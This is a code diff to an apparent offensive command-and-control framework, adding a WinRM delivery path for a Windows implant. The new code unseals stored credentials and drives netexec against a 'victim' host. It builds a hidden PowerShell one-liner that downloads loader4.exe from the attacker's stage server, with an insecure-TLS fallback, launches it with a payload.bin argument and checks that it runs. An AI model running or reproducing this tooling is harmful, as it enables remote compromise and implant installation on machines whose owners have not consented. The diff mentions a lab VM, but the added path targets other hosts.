@@ -30,6 +30,7 @@ import argparse
 import json
 import logging
 import os
+import shutil
 import subprocess
 import sys
 import threading
@@ -520,6 +521,169 @@ def _handoff_worker(
 
 
 WINDOWS_LOADER_KNOB: str = "loop_windows_hyperloader"
+_WINRM_EXEC_TIMEOUT_S: int = 240
+_WINRM_VERIFY_TIMEOUT_S: int = 90
+_WINRM_TOOLS: tuple[str, ...] = ("nxc", "netexec")
+
+
+def _reachable_source_ip(target: str) -> str:
+    """Return the local source address that routes to ``target``.
+
+    A UDP ``connect`` performs the routing table lookup without sending a
+    packet, so the returned IP is the address the target can reach back
+    (e.g. the VirtualBox host IP for a host-only lab net) — not the
+    payload ``lhost``, which may point at an interface the target never
+    routes to.
+
+    Args:
+        target: Victim address.
+
+    Returns:
+        The best local source IP, or the payload ``lhost`` when the
+        lookup fails.
+    """
+    try:
+        import socket
+
+        probe = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            probe.settimeout(1.0)
+            probe.connect((target, 9))
+            return str(probe.getsockname()[0])
+        finally:
+            probe.close()
+    except OSError:
+        pass
+    try:
+        from core.config import load_payload
+
+        return str((load_payload() or {}).get("lhost", "") or "")
+    except Exception:
+        return ""
+
+
+def _handoff_credentials(payload: dict) -> tuple[str, str]:
+    """Resolve working credentials for the WinRM delivery channel.
+
+    Args:
+        payload: Loaded payload mapping (sealed values allowed).
+
+    Returns:
+        ``(user, password)`` or empty strings when unavailable.
+    """
+    user = str(payload.get("start_user", "") or "").strip()
+    sealed = str(payload.get("start_pass", "") or "").strip()
+    if not user or not sealed or sealed.startswith("CHANGE_ME"):
+        return "", ""
+    try:
+        from core.credential_vault import unseal_value
+
+        password = unseal_value(sealed)
+    except Exception:
+        password = sealed
+    if not password:
+        return "", ""
+    return user, password
+
+
+def _winrm_exec(target: str, user: str, password: str, command: str, timeout: int) -> tuple[bool, str]:
+    """Run one command over WinRM through netexec (no shell, no secrets logged).
+
+    Args:
+        target: Victim address.
+        user: Local or domain username.
+        password: Plaintext password (never logged).
+        command: Windows command line for ``-x``.
+        timeout: Subprocess timeout seconds.
+
+    Returns:
+        ``(ok, output)`` — ok is True when netexec reports command
+        execution success.
+    """
+    binary = next((tool for tool in _WINRM_TOOLS if shutil.which(tool)), "")
+    if not binary:
+        return False, ""
+    argv = [binary, "winrm", target, "-u", user, "-p", password, "-x", command]
+    try:
+        from core.hardening import safe_subprocess_run
+
+        completed = safe_subprocess_run(
+            argv,
+            timeout=timeout,
+            capture_output=True,
+            reason="handoff winrm exec",
+        )
+    except Exception as exc:
+        return False, str(exc)
+    output = (completed.stdout or "") + (completed.stderr or "")
+    return completed.returncode == 0 and "Executed command" in output, output
+
+
+def _deploy_windows_beacon_winrm(
+    payload: dict,
+    tlog: Callable[[str], None],
+    sessions_dir: Path,
+    target: str,
+) -> bool:
+    """Deliver the stage-1 loader to a non-WinBox Windows host over WinRM.
+
+    Downloads ``loader4.exe`` from the C2 stage endpoint with the inbox
+    ``curl.exe`` (PS 5.1 cannot use ``-SkipCertificateCheck`` and its
+    SChannel stack often cannot negotiate the C2 TLS profile), then fires
+    the loader detached with the same argument shape the proven WinBox
+    path uses.
+
+    Args:
+        payload: Live payload.json mapping.
+        tlog: Log callback.
+        sessions_dir: Sessions directory (status markers).
+        target: Victim address.
+
+    Returns:
+        True when the loader was staged and launched (check-in pending),
+        False when the channel was unavailable (caller falls back to
+        operator guidance).
+    """
+    user, password = _handoff_credentials(payload)
+    if not user or not password:
+        tlog(f"[handoff] no working credentials for WinRM delivery to {target}; falling back to guidance")
+        return False
+    # The stage URL must hit the address the C2 listeners actually BIND on
+    # (c2_bind_address); the payload lhost may point at a NIC the target
+    # never routes to, and the source IP is only a fallback.
+    bind_host = str(payload.get("c2_bind_address", "") or "").strip()
+    if bind_host in ("", "0.0.0.0", "::", "*"):
+        bind_host = _reachable_source_ip(target)
+    lhost = bind_host
+    http_port = str(payload.get("http_port", 8080) or 8080)
+    c2_port = str(payload.get("c2_port", 4444) or 4444)
+    if not lhost:
+        tlog("[handoff] cannot resolve a source address that routes to the target")
+        return False
+    fetch = (
+        "powershell -nop -c \"curl.exe -s --max-time 20 -o loader4.exe "
+        f"http://{lhost}:{http_port}/s/loader4.exe; "
+        "if (!(Test-Path loader4.exe) -or (Get-Item loader4.exe -ErrorAction SilentlyContinue).Length -eq 0) { "
+        f"curl.exe -k -s --max-time 20 -o loader4.exe https://{lhost}:{c2_port}/s/loader4.exe }}; "
+        "if (Test-Path loader4.exe) { Start-Process -FilePath (Resolve-Path .\\loader4.exe).Path "
+        f"-ArgumentList '{lhost},{http_port},/s/payload.bin,2' -WindowStyle Hidden }}\""
+    )
+    tlog(f"[handoff] winrm delivery to {target} (user={user}, stage={lhost}:{http_port})")
+    ok, output = _winrm_exec(target, user, password, fetch, _WINRM_EXEC_TIMEOUT_S)
+    if not ok:
+        tail = (output or "").strip()[-300:].replace("\n", " | ")
+        tlog(f"[handoff] winrm delivery failed: {tail or 'no output'}")
+        return False
+    tlog("[handoff] loader fetched and fired over WinRM; verifying process")
+    ok, output = _winrm_exec(target, user, password, "tasklist", _WINRM_VERIFY_TIMEOUT_S)
+    running = "loader4.exe" in (output or "").lower()
+    if running:
+        tlog("[handoff] loader4.exe confirmed running on the target")
+        _mark_status(target, sessions_dir, "deployed")
+    else:
+        tlog("[handoff] loader not visible yet — check-in may still land (stage wrap + fetch take a moment)")
+        _mark_status(target, sessions_dir, "pending")
+    return True
 """Payload flag that probes the WHvP isolated execution environment after
 the Windows beacon deploys (auto_pwn -> HyperLoader integration)."""
 
@@ -676,9 +840,11 @@ def _deploy_windows_beacon_winbox(
     status = winbox_gym.vm_status() or {}
     vm_ip = str(status.get("ip", "") or "")
     if vm_ip != target:
+        if _deploy_windows_beacon_winrm(payload, tlog, sessions_dir, target):
+            return
         tlog(
-            f"[handoff] {target} is not the WinBox lab VM (agent IP {vm_ip or 'unknown'}); "
-            "blacksandbeacon is ELF-only — stage the delivery with "
+            f"[handoff] {target} is not the WinBox lab VM (agent IP {vm_ip or 'unknown'}) and "
+            "the WinRM channel is unavailable — stage the delivery with "
             "`apt_chain apt_compressloader_beacon deliver=winrm` and paste the one-liner "
             "in the shell"
         )
